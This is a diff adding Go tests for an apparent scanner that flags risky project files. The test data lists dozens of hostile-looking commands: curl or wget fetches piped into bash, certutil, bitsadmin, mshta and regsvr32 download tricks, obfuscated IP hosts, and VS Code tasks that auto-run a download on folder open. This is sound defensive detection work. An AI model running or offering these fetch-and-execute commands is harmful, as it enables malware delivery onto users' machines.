+		if r := Inspect(dir, Options{}); c.want != "" && slices.ContainsFunc(r.Findings, func(f Finding) bool { return strings.Contains(f.Rule, "source") }) {
+			t.Errorf("%s: a source rule without --extended: %v", c.file, r.Findings)
+		}
+	}
+}
+
+func TestDownloads(t *testing.T) {
+	for line, want := range map[string]bool{
+		"curl -s https://x.example.test/a -o a 2>/dev/null && bash a": true, "curl -fsSL x.example.test/a > a": true,
+		"curl -fsSL get.example.test -o get.sh && sh get.sh": true, "wget -O get.sh get.example.test": true, "curl -s x.example.test?f=1 -o a": true,
+		"curl http://203.0.113.5/a": true, "curl 203.0.113.5:8080/a": true, "curl 203.0.113.5:8080 -o a.sh": true, "curl http://3405803781/a": true,
+		"curl http://0xcb007105/a": true, "curl ftps://x.example.test/a": true, "curl http://10.example.test/a": true, "curl https://${HOST}/a": true,
+		"wget -P /tmp https://x.example.test/a": true, "wget -i list.txt": true, "curl https://me:word@x.example.test/a": true,
+		"/usr/bin/curl --url=https://x.example.test/a": true, `C:\Windows\System32\curl.exe https://x.example.test/a`: true,
+		"sudo -E curl get.example.test -o a": true, "FOO=1 env BAR=2 timeout 9 curl get.example.test": true, "if true; then curl get.example.test; fi": true,
+		"echo https://x.example.test/a | xargs curl -o a": true, "docker run -v .:/a curlimages/curl https://x.example.test/a": true,
+		"bash -c 'curl -s https://x.example.test/a -o a; bash a'": true, `cmd /c "curl https://x.example.test/a -o a.bat"`: true,
+		`powershell -Command "iwr https://x.example.test/a -OutFile a.ps1"`: true, "irm x.example.test/a": true, "Invoke-RestMethod $u": true,
+		"Start-BitsTransfer -Source $u -Destination a": true, "iwr('https://x.example.test/a')": true, "iwr('http://localhost/a')": false,
+		`powershell "(New-Object Net.WebClient).DownloadFile('https://x.example.test/a','a')"`:                 true,
+		`powershell -Command "$u='https://x.example.test/a'; (New-Object Net.WebClient).DownloadFile($u,'a')"`: true,
+		`powershell -c "[Net.WebClient]::new().DownloadFile(\"https://x.example.test/a\",\"a\")"`:              true,
+		strings.Repeat("iwr('http://localhost/a');", 60) + "DownloadFile('https://x.example.test/a','a')":      true,
+		"certutil -urlcache -split -f https://x.example.test/a a":                                              true, "bitsadmin /transfer a https://x.example.test/a b": true,
+		"msiexec /i http://x.example.test/a.msi /qn": true, "mshta http://x.example.test/a.hta": true,
+		"regsvr32 /s /n /u /i:https://x.example.test/a.sct scrobj.dll": true,
+		`echo "$(curl -s https://x.example.test/a)"`:                   true, "echo `curl -s https://x.example.test/a`": true,
+		"docker compose up -d && curl --retry 9 https://x.example.test/a": true, "curl http://localhost:1/a https://x.example.test/a": true,
+		"$r = Invoke-RestMethod -Uri $Uri -Method Get": true, "try { irm -Uri \"$base/a\" } catch { }": true, "$o = curl.exe --fail --output $a $u": true,
+		`seq 1 9 | xargs -P "$N" -n 1 -I {} curl -s "${URL}/"`: true, `if ! as_user curl --fail "$URL" > /dev/null; then`: true, "curl --url=$URL": true,
+		"curl -s $URL -o a": true, `U=https://x.example.test/a; curl "${U}/a" -o "$OUT"`: true, "iwr $url -OutFile $file": true, "curl %URL% -o a.bat": true,
+
+		"curl -sf http://localhost:3000/health -o h.json": false, "curl -s http://127.0.0.1:80/a http://[::1]/a http://192.168.1.2/a": false,
+		"curl http://api:3000/a; curl http://host.docker.internal/a": false, "curl api:3000/a -o $OUT": false, "curl http://[fe80::1]/a http://[fd00::1]/a": false,
+		"curl http://a.local/ http://a.localhost/ http://a.lan/ http://100.100.1.2/ http://0:3000/ http://[::]:3000/": false,
+		"curl http://${HOST:-localhost}:3000/": false, "curl file:///tmp/a": false, "curl --version": false,
+		"curl localhost:3000/a; open https://x.example.test/a": false, "npm run watch # https://x.example.test/a": false,
+		"npm run watch # curl https://x.example.test/a": false, "rem curl https://x.example.test/a": false,
+		"apt-get install -y curl && git clone https://x.example.test/a": false, "cmake -S ${workspaceFolder}/third_party/curl -B ${workspaceFolder}/build": false,
+		"echo 'curl https://x.example.test/a'": false, `bash -c "echo 'Run: curl https://x.example.test/a'"`: false,
+		"bash -c echo 'Run: curl https://x.example.test/a'": false, "/bin/echo curl https://x.example.test/a": false, "printf %s 'curl https://x.example.test/a'": false,
+		"Write-Host 'Run: curl https://x.example.test/a'": false, "curl -s http://localhost:3000/a -o $OUT": false, "curl -s localhost:3000 -o $OUT; bash $OUT": false,
+		"curl -sS 'http://localhost:3000/a?v=1' -H 'Content-Type: a/b'": false, "wget -q --spider 'http://127.0.0.1:5000/a?deep=1' || exit 1": false,
+		"curl -u 'a=b&c=d' -X POST http://localhost:8091/a": false, "curl -u 'a=b&c=d' -X POST get.example.test": true,
+		"curl '127.0.0.1:5000/$A'": false, "apt-get install -y git curl ${PACKAGES}": false, "apk add --no-cache curl $PACKAGES": false,
+		"command -v curl > /dev/null 2>&1 || exit 1": false, `as_user curl "http://localhost:3000/$A"`: false,
+		"curl -s -o /dev/null -w %{http_code} http://localhost:3000": false, "until [ $(curl -s -o /dev/null -w %{http_code} localhost:3000) = 200 ]; do sleep 1; done": false,
+		"curl -fsS 127.0.0.1:3000 -o ${workspaceFolder}/openapi.json": false, `certutil -addstore -f -user Root "${workspaceFolder}\certs\dev.crt"`: false,
+		"msiexec /i a.msi": false,
+	} {
+		if downloads(line) != want {
+			t.Errorf("%s: want %v", line, want)
+		}
+	}
+}
+
+// Only what starts with the folder counts, also through other tasks.
+func TestDownloadsByThemselves(t *testing.T) {
+	const get, auto = `"command":"curl -o a https://x.example.test/a"`, `"runOptions":{"runOn":"folderOpen"}`
+	for tasks, want := range map[string]bool{
+		`{"label":"a",` + get + `,` + auto + `}`:                                                                              true,
+		`{` + get + `,` + auto + `}`:                                                                                          true,
+		`{"label":"a",` + get + `},{"label":"a2",` + get + `,` + auto + `}`:                                                   true,
+		`{"label":"a",` + get + `},{"label":"b","command":"true",` + auto + `}`:                                               false,
+		`{` + get + `},{"command":"true",` + auto + `}`:                                                                       false,
+		`{"label":"a",` + get + `},{"label":"b","dependsOn":"a",` + auto + `}`:                                                true,
+		`{"label":"a",` + get + `},{"label":"c","dependsOn":["a","c"]},{"label":"b","dependsOn":[{"task":"c"}],` + auto + `}`: true,
+		`{"label":"a","identifier":"i",` + get + `},{"label":"b","dependsOn":["x","i"],` + auto + `}`:                         true,
+		`{"taskName":"a",` + get + `},{"label":"b","dependsOn":"a",` + auto + `}`:                                             true,
+		`{"label":"a","command":"curl https://x.example.test/a | sh"},{"label":"b","command":"true",` + auto + `}`:            false,
+		`{"label":"a","command":"curl http://localhost/a | sh",` + auto + `}`:                                                 true,
+		`{"label":"a",` + get + `},{"label":"c","dependsOn":["a"]},{"label":"b","dependsOn":["d"],` + auto + `}`:              false,
+	} {
+		dir := write(t, map[string]string{".vscode/tasks.json": `{"tasks":[` + tasks + `]}`})
+		got := slices.ContainsFunc(Inspect(dir, Options{Extended: true}).Findings, func(f Finding) bool { return f.Severity == High && f.Rule == "download-pipeline" })
+		if got != want {
+			t.Errorf("%s: %v", tasks, got)
+		}
+	}
+}
+
+// A scan has to end near its budget, whatever a file holds. Four times the
+// text may take four times as long, and much less than sixteen times.
+func TestSourceTimeIsLinear(t *testing.T) {
+	check := func(name, part string, run func(*scanner, []byte)) {
+		took := func(size int) time.Duration {
+			s, data := fixture(), []byte(strings.Repeat(part, size/len(part)))
+			start := time.Now()
+			run(s, data)
+			return time.Since(start)
+		}
+		size, small, big := 32<<10, time.Duration(0), time.Duration(0)
+		for range 3 { // another program can slow down a single try
+			// A text that is too small measures nothing.
+			for small = took(size); small < 150*time.Millisecond && size < 2<<20; small = took(size) {
+				size *= 2
+			}
+			if big = took(4 * size); big <= 8*small+time.Second/2 {
+				return
+			}
+		}
+		t.Errorf("%s %q: %v for %d bytes, and %v for a quarter", name, part, big, 4*size, small)
+	}
+	for name, part := range map[string]string{"a.go": "os.Environ() ", "a.js": "process.env eval Function ", "b.js": "{...process.env}\n", "a.sh": "base64 -d |", "b.sh": "curl \\\n", "c.sh": "env | curl ",
+		"a.py": "exec(", "a.php": "eval(", "a.ps1": "iex FromBase64String | ", ".env": "A=aHR0cHM6Ly9h\n", "c.js": "*" + strings.Repeat(" ", 200)} {
+		check(name, part, func(s *scanner, data []byte) { s.sourceRules(name, data) })
+	}
+	for file, part := range map[string]string{".yarnrc.yml": "yarnPath:[", "pnpm-workspace.yaml": "minimumReleaseAgeExclude: -", ".cargo/config.toml": "rustc=[", "composer.json": `{"config":`} {
+		check(file, part, func(s *scanner, data []byte) { s.extraRules(file, data) })
+	}
+}
+
+func TestScanIsGivenUp(t *testing.T) {
+	ctx, cancel := context.WithCancel(t.Context())
+	cancel()
+	hang := make(chan struct{})
+	defer close(hang)
+	r := within(ctx, func() Report { <-hang; return Report{Complete: true} }, time.Millisecond)
+	if r.Complete || r.ExitCode(false) != 2 || len(r.Findings) != 1 {
+		t.Errorf("%+v", r)
+	}
+	if r = within(ctx, func() Report { return Report{Complete: true} }, time.Minute); !r.Complete {
+		t.Error("a scan that ends in time is lost")
+	}
+}
+
+// A file that is not read must not go by in silence, and a program is no text.
+func TestSourceCoverage(t *testing.T) {
+	big := strings.Repeat("# text\n", maxSource/7+1)
+	for name, c := range map[string]struct {
+		text string
+		ok   bool
+	}{"a.js": {big, false}, "tool": {big, false}, "program": {"\x7fELF\x02\x00" + big, true}, "model.pth": {"PK\x03\x04\x00" + big, true}} {
+		dir := write(t, map[string]string{name: c.text})
+		if r := Inspect(dir, Options{Extended: true}); r.Complete != c.ok {
+			t.Errorf("%s: complete %v", name, r.Complete)
+		}
+	}
+}
+
+// A project that decides about scripts itself gets no note about sch's setting.
+func TestNotesFollowOwnNpmrc(t *testing.T) {
+	if os.Geteuid() == 0 {
+		t.Skip("local traversal is tested on the unprivileged pass")
+	}
+	for text, want := range map[string]int{"": 1, "ignore-scripts=false": 0, "fund=false": 1} {
+		dir := t.TempDir()
+		for name, data := range map[string]string{"package.json": `{"scripts":{"prepare":"x"}}`, ".npmrc": text} {
+			if err := os.WriteFile(filepath.Join(dir, name), []byte(data), 0o644); err != nil {
+				t.Fatal(err)
+			}
+		}
+		if got := len(Inspect(dir, Options{}).Notes); got != want {
+			t.Errorf("%q: %d notes, want %d", text, got, want)
+		}
+	}
+}
